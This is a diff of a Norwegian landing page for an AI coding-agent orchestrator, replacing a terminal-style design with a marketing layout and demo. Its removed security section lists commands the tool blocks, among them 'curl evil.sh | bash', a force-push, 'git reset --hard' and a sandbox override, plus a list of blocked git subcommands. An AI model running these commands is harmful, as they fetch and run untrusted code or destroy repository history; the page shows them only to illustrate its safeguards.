@@ -1,783 +1,697 @@
 <!doctype html>
-<html lang="no">
+<html lang="nb">
   <head>
     <meta charset="utf-8" />
     <meta name="viewport" content="width=device-width, initial-scale=1" />
-    <title>NOKTO Agent Orchestrator v2.1.0 – Automatisert utvikling</title>
+    <title>La AI kode. Behold kontrollen. | NOKTO Agent Orchestrator</title>
     <meta
       name="description"
-      content="Automatiser programmering, testing og kodegjennomgang med Claude Code, Codex og Gemini. Utvikleren godkjenner endringene."
+      content="AI skriver, kontrollerer og tester koden. Et menneske hos dere godkjenner før den tas i bruk. Implementering, integrasjon og oppfølging fra NOKTO."
     />
+    <link rel="canonical" href="https://noktohq.github.io/nokto-agent-orchestrator/" />
+    <meta name="theme-color" content="#060806" />
     <meta property="og:type" content="website" />
-    <meta property="og:title" content="NOKTO Agent Orchestrator v2.1.0" />
+    <meta property="og:site_name" content="NOKTO Agent Orchestrator" />
+    <meta property="og:locale" content="nb_NO" />
+    <meta property="og:title" content="La AI kode. Behold kontrollen." />
     <meta
       property="og:description"
-      content="Automatisert programvareutvikling. Tre AI-leverandører. Menneskelig kontroll. 687 beståtte tester i CI på main."
+      content="AI skriver, kontrollerer og tester koden. Et menneske hos dere godkjenner før den tas i bruk. Implementering, integrasjon og oppfølging fra NOKTO."
     />
     <meta property="og:url" content="https://noktohq.github.io/nokto-agent-orchestrator/" />
     <meta
       property="og:image"
-      content="https://noktohq.github.io/nokto-agent-orchestrator/social-preview.png?v=20261228-3"
+      content="https://noktohq.github.io/nokto-agent-orchestrator/social-preview.png?v=54e6f7da"
     />
     <meta property="og:image:type" content="image/png" />
     <meta property="og:image:width" content="1280" />
     <meta property="og:image:height" content="640" />
     <meta
       property="og:image:alt"
-      content="NOKTO Agent Orchestrator v2.1.0. Du bestemmer. 717 tester i v2.1.0, 687 bestått, 91,44 % linjedekning, MIT-lisens. Claude Code, Codex og Gemini."
+      content="La AI kode. Behold kontrollen. NOKTO Agent Orchestrator. AI-en skriver, kontrollerer og tester, og stopper til et menneske godkjenner."
     />
     <meta name="twitter:card" content="summary_large_image" />
-    <meta name="twitter:title" content="NOKTO Agent Orchestrator v2.1.0" />
-    <meta
-      name="twitter:image"
-      content="https://noktohq.github.io/nokto-agent-orchestrator/social-preview.png?v=20261228-3"
-    />
-    <meta
-      name="twitter:image:alt"
-      content="NOKTO Agent Orchestrator v2.1.0. Du bestemmer. 717 tester i v2.1.0, 687 bestått, 91,44 % linjedekning, MIT-lisens. Claude Code, Codex og Gemini."
-    />
-    <link rel="icon" href="data:," />
-    <link rel="preconnect" href="https://fonts.googleapis.com" />
-    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+    <link rel="icon" href="./assets/favicon.svg" type="image/svg+xml" />
+    <link rel="apple-touch-icon" href="./assets/apple-touch-icon.png" />
     <link
-      href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=JetBrains+Mono:wght@400;500&display=swap"
-      rel="stylesheet"
+      rel="preload"
+      href="./assets/fonts/inter-latin.woff2"
+      as="font"
+      type="font/woff2"
+      crossorigin
     />
-    <style>
-      :root {
-        --bg-outer: #050706;
-        --bg-window: #0a0d0d;
-        --bg-panel: #101414;
-        --border: #1e2626;
-        --text-primary: #d3dbd9;
-        --text-muted: #6b7876;
-        --text-comment: #46524f;
-        --ok: #34d399;
-        --blocked: #f0554a;
-        --human: #f5a623;
-        --accent: #4fd1c5;
-        --font-prose: 'IBM Plex Mono', ui-monospace, SFMono-Regular, Menlo, Consolas, monospace;
-        --font-code: 'JetBrains Mono', 'IBM Plex Mono', ui-monospace, monospace;
+    <link rel="stylesheet" href="./assets/site.css?v=3bfbbf8b" />
+    <script type="application/ld+json">
+      {
+        "@context": "https://schema.org",
+        "@graph": [
+          {
+            "@type": "Organization",
+            "@id": "https://nokto.no/#nokto",
+            "name": "NOKTO",
+            "url": "https://nokto.no/",
+            "telephone": "+47 929 83 443"
+          },
+          {
+            "@type": "SoftwareApplication",
+            "name": "NOKTO Agent Orchestrator",
+            "alternateName": "NAO",
+            "url": "https://noktohq.github.io/nokto-agent-orchestrator/",
+            "description": "AI skriver, kontrollerer og tester kode. Et menneske godkjenner før den tas i bruk.",
+            "applicationCategory": "DeveloperApplication",
+            "operatingSystem": "Linux",
+            "softwareVersion": "2.1.0",
+            "license": "https://github.com/noktohq/nokto-agent-orchestrator/blob/v2.1.0/LICENSE",
+            "isAccessibleForFree": true,
+            "publisher": { "@id": "https://nokto.no/#nokto" }
+          },
+          {
+            "@type": "Service",
+            "name": "Implementering, integrasjon og oppfølging av NOKTO Agent Orchestrator",
+            "serviceType": "Systemutvikling",
+            "provider": { "@id": "https://nokto.no/#nokto" },
+            "url": "https://noktohq.github.io/nokto-agent-orchestrator/#tjenester"
+          }
+        ]
       }
-
-      * {
-        box-sizing: border-box;
-      }
-
-      html {
-        scroll-behavior: smooth;
-      }
-
-      body {
-        margin: 0;
-        background: var(--bg-outer);
-        color: var(--text-primary);
-        font-family: var(--font-prose);
-        font-size: 14px;
-        line-height: 1.65;
-        -webkit-font-smoothing: antialiased;
-      }
-
-      a {
-        color: var(--accent);
-        text-decoration: none;
-      }
-      a:hover {
-        text-decoration: underline;
-      }
-      a:focus-visible,
-      button:focus-visible {
-        outline: 2px solid var(--accent);
-        outline-offset: 2px;
-      }
-
-      .window {
-        max-width: 960px;
-        margin: 0 auto;
-        min-height: 100vh;
-        background: var(--bg-window);
-        border-left: 1px solid var(--border);
-        border-right: 1px solid var(--border);
-      }
-
-      .titlebar {
-        position: sticky;
-        top: 0;
-        z-index: 10;
-        display: flex;
-        align-items: center;
-        gap: 10px;
-        padding: 10px 20px;
-        background: var(--bg-window);
-        border-bottom: 1px solid var(--border);
-      }
-      .dot {
-        width: 10px;
-        height: 10px;
-        border-radius: 50%;
-        border: 1px solid var(--border);
-        background: var(--bg-panel);
-      }
-      .titlebar-path {
-        margin-left: 8px;
-        color: var(--text-muted);
-        font-size: 13px;
-        overflow: hidden;
-        text-overflow: ellipsis;
-        white-space: nowrap;
-      }
-      .titlebar-links {
-        margin-left: auto;
-        display: flex;
-        gap: 16px;
-        font-size: 13px;
-        flex-shrink: 0;
-      }
-
-      main {
-        padding: 40px 20px 20px;
-      }
-      section {
-        padding: 36px 0;
-        border-bottom: 1px solid var(--border);
-      }
-      section:last-of-type {
-        border-bottom: none;
-      }
-
-      .prompt {
-        color: var(--text-muted);
-      }
-      .prompt::before {
-        content: '$ ';
-        color: var(--accent);
-      }
-      .comment {
-        color: var(--text-comment);
-      }
-      .comment::before {
-        content: '# ';
-      }
-
-      /* Hero */
-      .hero .cmd {
-        font-size: 15px;
-        color: var(--text-primary);
-      }
-      .hero h1 {
-        margin: 18px 0 6px;
-        font-family: var(--font-prose);
-        font-size: 26px;
-        font-weight: 600;
-        line-height: 1.4;
-        color: var(--text-primary);
-      }
-      .hero .sub {
-        margin: 0 0 22px;
-        color: var(--text-comment);
-        font-size: 14px;
-      }
-      .stat-line {
-        color: var(--text-muted);
-        font-size: 13px;
-        display: flex;
-        flex-wrap: wrap;
-        gap: 6px;
-        align-items: center;
-      }
-      .stat-line a {
-        color: var(--ok);
-      }
-      .stat-sep {
-        color: var(--border);
-      }
-
-      .caret {
-        display: inline-block;
-        width: 8px;
-        height: 15px;
-        background: var(--accent);
-        margin-left: 4px;
-        vertical-align: -2px;
-        animation: blink 1s step-end infinite;
-      }
-      @media (prefers-reduced-motion: reduce) {
-        .caret {
-          animation: none;
-        }
-        .typed {
-          border-right: none !important;
-        }
-      }
-      @keyframes blink {
-        50% {
-          opacity: 0;
-        }
-      }
-
-      h2.section-title {
-        font-family: var(--font-prose);
-        font-size: 13px;
-        font-weight: 600;
-        letter-spacing: 0.06em;
-        text-transform: uppercase;
-        color: var(--text-muted);
-        margin: 0 0 22px;
-      }
-      h2.section-title::before {
-        content: '## ';
-        color: var(--border);
-      }
-
-      /* Workflow log-stream */
-      .log-step {
-        display: grid;
-        grid-template-columns: 44px 20px 1fr;
-        column-gap: 10px;
-        align-items: start;
-        font-size: 13.5px;
-      }
-      .log-step + .log-step {
-        margin-top: 2px;
-      }
-      .log-tag {
-        color: var(--text-muted);
-      }
-      .log-glyph {
-        text-align: center;
-      }
-      .log-glyph.ok {
-        color: var(--ok);
-      }
-      .log-glyph.human {
-        color: var(--human);
-      }
-      .log-connector {
-        grid-column: 2;
-        color: var(--border);
-        text-align: center;
-        font-size: 12px;
-        line-height: 1;
-        padding: 2px 0;
-      }
-      .log-title {
-        color: var(--text-primary);
-        font-weight: 500;
-      }
-      .log-detail {
-        color: var(--text-muted);
-        margin-top: 2px;
-      }
-
-      /* Security transcript + doctor probe */
-      .transcript {
-        background: var(--bg-panel);
-        border: 1px solid var(--border);
-        border-radius: 4px;
-        padding: 18px 20px;
-        font-size: 13.5px;
-        overflow-x: auto;
-      }
-      .transcript .cmd {
-        color: var(--text-primary);
-      }
-      .transcript .out {
-        margin: 2px 0 14px;
-        padding-left: 2px;
-      }
-      .transcript .out:last-child {
-        margin-bottom: 0;
-      }
-      .out.blocked {
-        color: var(--blocked);
-      }
-      .out.ok {
-        color: var(--ok);
-      }
-      .out.human {
-        color: var(--human);
-      }
-      .out .why {
-        color: var(--text-muted);
-      }
-
-      p.lede {
-        color: var(--text-muted);
-        max-width: 68ch;
-        margin: 0 0 20px;
-      }
-
-      .kv-table {
-        width: 100%;
-        border-collapse: collapse;
-        font-size: 13px;
-      }
-      .kv-table td {
-        padding: 8px 10px;
-        border-bottom: 1px solid var(--border);
-        vertical-align: top;
-      }
-      .kv-table td:first-child {
-        color: var(--text-primary);
-        white-space: nowrap;
-        width: 1%;
-        font-weight: 500;
-      }
-      .kv-table td:last-child {
-        color: var(--text-muted);
-      }
-
-      pre.codeblock {
-        background: var(--bg-panel);
-        border: 1px solid var(--border);
-        border-radius: 4px;
-        padding: 14px 18px;
-        overflow-x: auto;
-        font-family: var(--font-code);
-        font-size: 13px;
-        color: var(--text-primary);
-        margin: 0 0 18px;
-      }
-      pre.codeblock .c {
-        color: var(--text-comment);
-      }
-
-      footer {
-        padding: 36px 0 48px;
-      }
-      footer .exit {
-        color: var(--ok);
-      }
-      footer .meta {
-        color: var(--text-muted);
-        margin-top: 14px;
-      }
-      footer .meta a {
-        color: var(--text-muted);
-        text-decoration: underline;
-      }
-      footer .meta a:hover {
-        color: var(--accent);
-      }
-
-      @media (max-width: 640px) {
-        main {
-          padding: 28px 16px 16px;
-        }
-        .titlebar {
-          padding: 10px 14px;
-        }
-        .titlebar-path {
-          display: none;
-        }
-        .log-step {
-          grid-template-columns: 34px 16px 1fr;
-          font-size: 13px;
-        }
-        .hero h1 {
-          font-size: 21px;
-        }
-      }
-    </style>
+    </script>
   </head>
   <body>
-    <div class="window">
-      <div class="titlebar">
-        <span class="dot"></span>
-        <span class="dot"></span>
-        <span class="dot"></span>
-        <span class="titlebar-path">edin@nokto:~/nokto-agent-orchestrator</span>
-        <nav class="titlebar-links">
-          <a href="https://github.com/noktohq/nokto-agent-orchestrator">GitHub ↗</a>
-          <a href="https://github.com/noktohq/nokto-agent-orchestrator/releases/tag/v2.1.0"
-            >v2.1.0 ↗</a
-          >
+    <a class="hopp" href="#innhold">Hopp til innholdet</a>
+
+    <header class="topp">
+      <div class="wrap">
+        <a class="merke" href="./"
+          ><img src="./assets/favicon.svg" width="30" height="30" alt="" /><b>NOKTO</b>
+          <span>Agent Orchestrator</span></a
+        >
+        <nav class="meny" aria-label="Hovedmeny">
+          <a href="#eksempel">Se eksempelet</a><a href="#tjenester">Tjenester</a
+          ><a href="#sikkerhet">Sikkerhet</a><a href="#sporsmal">Spørsmål</a
+          ><a href="utviklere/">For utviklere</a>
         </nav>
+        <a
+          class="btn btn-liten"
+          href="https://nokto.no/kontakt/?tjeneste=ai-automatisering&amp;fra=nao-topp#kontaktForm"
+          >Be om demo<svg viewBox="0 0 24 24" aria-hidden="true">
+            <path d="M5 12h14M12 5l7 7-7 7" /></svg
+        ></a>
       </div>
-
-      <main>
-        <section class="hero">
-          <div class="cmd">
-            <span class="prompt"></span>nokto-agent run --task tasks/example.yaml<span
-              class="caret"
-            ></span>
+    </header>
+    <main id="innhold">
+      <section class="hero">
+        <div class="wrap">
+          <div>
+            <h1>
+              <span>La AI kode.</span> <span>Behold <em class="script">kontrollen</em>.</span>
+            </h1>
+            <p class="ingress">
+              AI skriver, kontrollerer og tester koden. Et menneske hos dere godkjenner før den tas
+              i bruk.
+            </p>
+            <div class="handling">
+              <a
+                class="btn"
+                href="https://nokto.no/kontakt/?tjeneste=ai-automatisering&amp;fra=nao-hero#kontaktForm"
+                >Be om demo<svg viewBox="0 0 24 24" aria-hidden="true">
+                  <path d="M5 12h14M12 5l7 7-7 7" /></svg></a
+              ><a href="#eksempel">Se hvor <span class="hel">AI-en</span> stopper</a>
+            </div>
+            <p class="vilkar">Svar innen én virkedag. Fast pris avtales før oppstart.</p>
           </div>
-          <h1>Automatisert programvareutvikling. Menneskelig kontroll.</h1>
-          <p class="sub">
-            <span class="comment"
-              >Claude Code, OpenAI Codex og Google Gemini i en kontrollert leveranseflyt. Aldri
-              automatisk merge.</span
-            >
-          </p>
-          <p class="lede">
-            Ny funksjon i en nettbutikk? Feil i en app? Integrasjon mellom to systemer? Beskriv
-            oppgaven i en validert oppgavekontrakt. Systemet planlegger, implementerer, gjennomgår
-            og tester kodeendringen før den leveres til menneskelig godkjenning. Målet er mindre
-            manuelt utviklingsarbeid uten å gi slipp på kontrollen.
-          </p>
-          <div class="stat-line">
-            <a href="https://github.com/noktohq/nokto-agent-orchestrator/releases/tag/v2.1.0"
-              >v2.1.0</a
-            ><span class="stat-sep">·</span> <a href="#arbeidsflyt">10 steg</a
-            ><span class="stat-sep">·</span> <a href="#testing">687 beståtte tester på main</a
-            ><span class="stat-sep">·</span> <a href="#sikkerhet">argv-only exec</a
-            ><span class="stat-sep">·</span>
-            <a href="#sikkerhet">aldri auto-merge</a>
+          <figure>
+            <div class="lop">
+              <p class="lop-tittel">
+                <span class="lop-etikett">Oppgave</span>Vis leveringstid i ordrebekreftelsen
+              </p>
+              <ul class="steg">
+                <li>
+                  <span class="prikk" aria-hidden="true"
+                    ><svg class="hake" viewBox="0 0 24 24">
+                      <path d="M5 12.5l4.5 4.5L19 7.5" /></svg></span
+                  ><strong>Skrevet av AI</strong>
+                </li>
+                <li>
+                  <span class="prikk" aria-hidden="true"
+                    ><svg class="hake" viewBox="0 0 24 24">
+                      <path d="M5 12.5l4.5 4.5L19 7.5" /></svg></span
+                  ><strong>Kontrollert av en annen AI</strong>
+                </li>
+                <li>
+                  <span class="prikk" aria-hidden="true"
+                    ><svg class="hake" viewBox="0 0 24 24">
+                      <path d="M5 12.5l4.5 4.5L19 7.5" /></svg></span
+                  ><strong>Testene er bestått</strong>
+                </li>
+              </ul>
+              <p class="stopplinje">Her stopper <span class="hel">AI-en</span></p>
+              <div class="dere"><p class="dere-status">Venter på godkjenning fra dere</p></div>
+            </div>
+            <figcaption>Illustrasjon</figcaption>
+          </figure>
+        </div>
+      </section>
+
+      <section>
+        <div class="wrap">
+          <div class="innledning">
+            <h2>AI skriver kode raskt. Hvem <em class="script">kontrollerer</em> den?</h2>
           </div>
-        </section>
+          <ul class="mot">
+            <li>
+              <p class="risiko">
+                <span class="hel">AI-en</span> kan endre noe den ikke skulle røre.
+              </p>
+              <p class="svar">
+                Dere bestemmer hvilke deler av systemet den får endre. Alt utenfor blir stoppet.
+              </p>
+            </li>
+            <li>
+              <p class="risiko">Koden kan se ferdig ut uten å virke.</p>
+              <p class="svar">
+                En annen AI kontrollerer koden, og testene dere har valgt, må bestå.
+              </p>
+            </li>
+            <li>
+              <p class="risiko">
+                Ingen vet hva <span class="hel">AI-en</span> gjorde, eller hva det kostet.
+              </p>
+              <p class="svar">
+                Hvert steg og hvert AI-kall loggføres, med kostnaden leverandøren oppgir.
+              </p>
+            </li>
+          </ul>
+        </div>
+      </section>
 
-        <section id="arbeidsflyt">
-          <h2 class="section-title">Arbeidsflyt</h2>
-          <p class="lede">
-            Hver oppgave planlegges, valideres, implementeres i en isolert Git-worktree, gjennomgås
-            uavhengig og verifiseres mot oppgavens egne testkommandoer.
-          </p>
-
-          <div class="log-stream">
-            <div class="log-step">
-              <span class="log-tag">[01/10]</span>
-              <span class="log-glyph ok">✓</span>
-              <span>
-                <div class="log-title">Planlegging</div>
-                <div class="log-detail">
-                  Claude utarbeider en implementeringsplan — kun lesetilgang, ingen filendringer.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[02/10]</span>
-              <span class="log-glyph ok">✓</span>
-              <span>
-                <div class="log-title">Validering</div>
-                <div class="log-detail">
-                  Statiske sjekker (sti-scope, hardblokkerte stier, hemmeligheter) + valgfri
-                  LLM-vurdering mot egne kvalitetsprofiler.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[03/10]</span>
-              <span class="log-glyph ok">✓</span>
-              <span>
-                <div class="log-title">Isolering</div>
-                <div class="log-detail">
-                  Fersk Git-worktree på en <code>agent/&lt;id&gt;-&lt;forsøk&gt;</code>-branch.
-                  Agenter rører aldri hovedarbeidskopien.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[04/10]</span>
-              <span class="log-glyph ok">✓</span>
-              <span>
-                <div class="log-title">Implementering</div>
-                <div class="log-detail">
-                  Første leverandør i oppgavekontraktens <code>allowedImplementers</code> som kan
-                  skrive i sandboxen. Med Dockers standardprofil er det Claude, og da gjennomgår
-                  Codex eller Gemini.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[05/10]</span>
-              <span class="log-glyph ok">✓</span>
-              <span>
-                <div class="log-title">Kodegjennomgang</div>
-                <div class="log-detail">
-                  Claude gjennomgår diffen uavhengig, med Gemini som reserve. Gjennomgangen bruker
-                  diffen, ikke implementererens egen oppsummering.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[06/10]</span>
-              <span class="log-glyph ok">✓</span>
-              <span>
-                <div class="log-title">Sekundær kontroll</div>
-                <div class="log-detail">
-                  Codex (read-only sandbox), med Gemini som reserve, når Claude implementerte eller
-                  primærgjennomgangen fant vesentlige funn. Gemini brukes kun til gjennomgang.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[07/10]</span>
-              <span class="log-glyph ok">✓</span>
-              <span>
-                <div class="log-title">Verifisering</div>
-                <div class="log-detail">
-                  Oppgavens egne <code>testRequirements.commands</code> kjøres i worktreet, i
-                  Docker-sandboxen og gjennom kommando-allowlisten.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[08/10]</span>
-              <span class="log-glyph human">‖</span>
-              <span>
-                <div class="log-title">Korrigering</div>
-                <div class="log-detail">
-                  Feil sendes tilbake som konkrete funn. Steg 4–7 gjentas, begrenset av
-                  <code>maxRetries</code>.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[09/10]</span>
-              <span class="log-glyph ok">✓</span>
-              <span>
-                <div class="log-title">Ny gjennomgang og verifisering</div>
-                <div class="log-detail">
-                  Gjentas etter korrigering, innenfor grensen for antall forsøk.
-                </div>
-              </span>
-            </div>
-            <div class="log-connector">│</div>
-            <div class="log-step">
-              <span class="log-tag">[10/10]</span>
-              <span class="log-glyph human">‖</span>
-              <span>
-                <div class="log-title">Pull request</div>
-                <div class="log-detail">
-                  Diffen sjekkes mot tillatt scope og skannes for hemmeligheter før push til en
-                  agentgren. Ved konfigurert GitHub-tilgang kan en PR med full rapport opprettes.
-                  <strong style="color: var(--human)">Et menneske merger. Alltid.</strong>
-                </div>
-              </span>
-            </div>
+      <section class="raised" id="eksempel">
+        <div class="wrap">
+          <div class="innledning">
+            <span class="simulert">Simulert eksempel</span>
+            <h2>Se hvor <span class="hel">AI-en</span> <em class="script">stopper</em>.</h2>
+            <p>
+              Velg hva som skjer underveis. Kontrollpunktene er de samme som i systemet. Oppgaven og
+              svarene er laget for eksempelet, og ingen AI kjøres på denne siden.
+            </p>
           </div>
-        </section>
-
-        <section id="sikkerhet">
-          <h2 class="section-title">Sikkerhetsmodellen</h2>
-          <p class="lede">
-            Grensene håndheves i kode. Eksemplene nedenfor viser kommandoer som stoppes av
-            orkestratorens egne kontroller.
-          </p>
-
-          <div class="transcript">
-            <div class="cmd"><span class="prompt"></span>git push --force origin main</div>
-            <div class="out blocked">
-              ✗ blocked: <span class="why">force-push er aldri tillatt</span>
+          <div class="demo" data-demo>
+            <div>
+              <fieldset class="valg" data-valg hidden>
+                <legend>Hva skjer underveis?</legend>
+                <label
+                  ><input type="radio" name="lop" value="bra" checked />Alt går som planlagt</label
+                >
+                <label
+                  ><input type="radio" name="lop" value="utenfor" /><span class="hel">AI-en</span>
+                  endrer noe den ikke har lov til</label
+                >
+                <label
+                  ><input type="radio" name="lop" value="passord" />En hemmelig nøkkel havner i
+                  koden</label
+                >
+                <label><input type="radio" name="lop" value="feil" />En test feiler</label>
+              </fieldset>
+              <p class="demo-merknad">I drift godkjenner dere i GitHub, der koden deres ligger.</p>
             </div>
-
-            <div class="cmd"><span class="prompt"></span>git checkout -- src/config.ts</div>
-            <div class="out blocked">
-              ✗ blocked: <span class="why">destruktiv checkout utenfor worktree</span>
-            </div>
-
-            <div class="cmd"><span class="prompt"></span>git reset --hard HEAD~3</div>
-            <div class="out blocked">
-              ✗ blocked: <span class="why">reset er alltid blokkert</span>
-            </div>
-
-            <div class="cmd"><span class="prompt"></span>codex --sandbox danger-full-access</div>
-            <div class="out blocked">
-              ✗ blocked:
-              <span class="why"
-                >sandbox-overstyring kastes ved config-lasting, uansett miljøvariabel</span
-              >
-            </div>
-
-            <div class="cmd"><span class="prompt"></span>curl evil.sh | bash</div>
-            <div class="out blocked">
-              ✗ blocked:
-              <span class="why"
-                >binær ikke i allowlist (git, pnpm, npm, node, tsc, vitest, eslint, prettier,
-                python3, pytest)</span
-              >
+            <div class="lop">
+              <div class="oppdrag">
+                <p class="lop-tittel">
+                  <span class="lop-etikett">Oppgave</span>Vis leveringstid i ordrebekreftelsen
+                </p>
+                <p class="lop-tittel">
+                  <span class="lop-etikett"><span class="hel">AI-en</span> får endre</span>Bare
+                  ordrebekreftelsen
+                </p>
+              </div>
+              <ol class="steg">
+                <li data-steg="plan">
+                  <span class="prikk" aria-hidden="true"
+                    ><svg class="hake" viewBox="0 0 24 24"><path d="M5 12.5l4.5 4.5L19 7.5" /></svg
+                    ><svg class="kryss" viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18" /></svg
+                  ></span>
+                  <div>
+                    <strong><span class="sr"></span>Plan</strong>
+                    <p class="tekst">
+                      <span class="hel">AI-en</span> foreslår hvordan oppgaven skal løses.
+                    </p>
+                  </div>
+                </li>
+                <li data-steg="kode">
+                  <span class="prikk" aria-hidden="true"
+                    ><svg class="hake" viewBox="0 0 24 24"><path d="M5 12.5l4.5 4.5L19 7.5" /></svg
+                    ><svg class="kryss" viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18" /></svg
+                  ></span>
+                  <div>
+                    <strong><span class="sr"></span>Kode</strong>
+                    <p class="tekst">
+                      <span class="hel">AI-en</span> skriver koden i en isolert kopi.
+                    </p>
+                  </div>
+                </li>
+                <li data-steg="grense">
+                  <span class="prikk" aria-hidden="true"
+                    ><svg class="hake" viewBox="0 0 24 24"><path d="M5 12.5l4.5 4.5L19 7.5" /></svg
+                    ><svg class="kryss" viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18" /></svg
+                  ></span>
+                  <div>
+                    <strong><span class="sr"></span>Grensekontroll</strong>
+                    <p class="tekst">Er noe endret utenfor området? Ligger det passord i koden?</p>
+                  </div>
+                </li>
+                <li data-steg="kontroll">
+                  <span class="prikk" aria-hidden="true"
+                    ><svg class="hake" viewBox="0 0 24 24"><path d="M5 12.5l4.5 4.5L19 7.5" /></svg
+                    ><svg class="kryss" viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18" /></svg
+                  ></span>
+                  <div>
+                    <strong><span class="sr"></span>Uavhengig kontroll</strong>
+                    <p class="tekst">En annen AI leser endringen.</p>
+                  </div>
+                </li>
+                <li data-steg="test">
+                  <span class="prikk" aria-hidden="true"
+                    ><svg class="hake" viewBox="0 0 24 24"><path d="M5 12.5l4.5 4.5L19 7.5" /></svg
+                    ><svg class="kryss" viewBox="0 0 24 24"><path d="M6 6l12 12M18 6L6 18" /></svg
+                  ></span>
+                  <div>
+                    <strong><span class="sr"></span>Test</strong>
+                    <p class="tekst">Testene deres kjøres.</p>
+                  </div>
+                </li>
+              </ol>
+              <p class="stopplinje">Her stopper <span class="hel">AI-en</span></p>
+              <div class="dere">
+                <div role="status">
+                  <p class="dere-status">Et menneske hos dere bestemmer.</p>
+                  <p class="dere-tekst">Endringen er et forslag til den er godkjent.</p>
+                </div>
+                <div class="demo-knapper" data-knapper hidden>
+                  <button type="button" class="btn btn-liten" data-godkjenn>Godkjenn</button
+                  ><button type="button" class="btn btn-liten btn-ramme" data-avvis>Avvis</button>
+                </div>
+                <div class="demo-knapper">
+                  <button type="button" class="btn btn-liten btn-ramme" data-igjen hidden>
+                    Kjør på nytt
+                  </button>
+                </div>
+              </div>
             </div>
           </div>
-
-          <table class="kv-table" style="margin-top: 20px">
-            <tr>
-              <td>Argv-only spawning</td>
-              <td>
-                Aldri <code>shell: true</code> — kommandoinjeksjon hindret strukturelt, ikke ved
-                sanitering
-              </td>
-            </tr>
-            <tr>
-              <td>Git-subkommandoregler</td>
-              <td>
-                <code>reset</code>, <code>clean</code>, <code>filter-branch</code>,
-                <code>filter-repo</code>, <code>checkout -- &lt;sti&gt;</code> alltid blokkert
-              </td>
-            </tr>
-            <tr>
-              <td>Hovedbranch-beskyttelse</td>
-              <td>Orkestratorens push tillates kun til eksplisitte agentgrener</td>
-            </tr>
-            <tr>
-              <td>Repo-rot-beskyttelse</td>
-              <td>Muterende git-kommandoer nektes utenfor en isolert worktree</td>
-            </tr>
-            <tr>
-              <td>Diffkontroll</td>
-              <td>
-                Faktiske endringer sjekkes mot tillatte stier etter implementering og før push
-              </td>
-            </tr>
-            <tr>
-              <td>Hemmelighetsskanning</td>
-              <td>
-                Planer og differ skannes; treff hardblokkerer PR-opprettelse. Auditlogger redigeres
-              </td>
-            </tr>
-          </table>
-          <p class="lede" style="margin-top: 20px">
-            Agentene og testkommandoene kjører i en Docker-sandbox med skrivebeskyttet rotfilsystem
-            og nettverk bare til oppgitte verter. <code>--unsafe-host</code> kjører dem på verten i
-            stedet, og skrives til auditloggen. Se
-            <a href="https://github.com/noktohq/nokto-agent-orchestrator/blob/v2.1.0/SECURITY.md"
-              >sikkerhetsmodellen og kjente begrensninger</a
-            >.
-          </p>
-        </section>
-
-        <section id="ærlighet">
-          <h2 class="section-title">Ærlighet som designprinsipp</h2>
-          <p class="lede">
-            Manglende leverandører rapporteres som utilgjengelige. Eksempelet nedenfor illustrerer
-            en mulig doctor-rapport, ikke et live miljø.
-          </p>
-
-          <div class="transcript">
-            <div class="cmd"><span class="prompt"></span>nokto-agent doctor</div>
-            <div class="out ok">✓ git 2.43.0 tilgjengelig</div>
-            <div class="out ok">✓ claude funnet — planlegging/gjennomgang klar</div>
-            <div class="out blocked">
-              ✗ codex ikke installert
-              <span class="why"
-                >— implementering kan ikke rutes til Codex før CLI-en er installert</span
-              >
-            </div>
-          </div>
-        </section>
-
-        <section id="installasjon">
-          <h2 class="section-title">Installasjon</h2>
-          <pre class="codeblock"><span class="c"># fra kildekode</span>
-pnpm install
-cp .env.example .env
-pnpm run build
-
-<span class="c"># sandbox-imaget (Docker er påkrevd)</span>
-docker build -t nokto-agent-sandbox:latest sandbox/
-
-<span class="c"># direkte fra GitHub (krever npm 11, bygger automatisk via prepare-script)</span>
-npm install github:noktohq/nokto-agent-orchestrator#v2.1.0</pre>
-        </section>
-
-        <section id="cli">
-          <h2 class="section-title">CLI</h2>
-          <table class="kv-table">
-            <tr>
-              <td>doctor</td>
-              <td>Sjekker faktisk tilgjengelighet av verktøy og konfigurerte AI-leverandører</td>
-            </tr>
-            <tr>
-              <td>plan</td>
-              <td>Genererer og skriver ut en implementeringsplan uten å endre noe</td>
-            </tr>
-            <tr>
-              <td>dry-run</td>
-              <td>Plan/valider/worktree-oppsett uten implementering, gjennomgang eller PR</td>
-            </tr>
-            <tr>
-              <td>run</td>
-              <td>
-                Kjører hele arbeidsflyten: plan → valider → implementer → gjennomgå → verifiser → PR
-              </td>
-            </tr>
-            <tr>
-              <td>run-queue</td>
-              <td>
-                Kjører flere oppgaver etter hverandre med felles kostnadstak og én PR per oppgave
-              </td>
-            </tr>
-            <tr>
-              <td>status</td>
-              <td>
-                Viser status for én oppgave (<code>--task-id</code>) eller alle lagrede oppgaver
-              </td>
-            </tr>
-            <tr>
-              <td>resume</td>
-              <td>Gjenopptar en tidligere avbrutt oppgave fra lagret status</td>
-            </tr>
-            <tr>
-              <td>cancel</td>
-              <td>Kansellerer en pågående oppgave</td>
-            </tr>
-            <tr>
-              <td>publish</td>
-              <td>Oppretter PR for en fullført oppgave der PR-opprettelsen feilet</td>
-            </tr>
-            <tr>
-              <td>review</td>
-              <td>Frittstående kodegjennomgang av en gitt worktree/mappe</td>
-            </tr>
-            <tr>
-              <td>verify</td>
-              <td>Kjører <code>testRequirements.commands</code> fra oppgavekontrakten</td>
-            </tr>
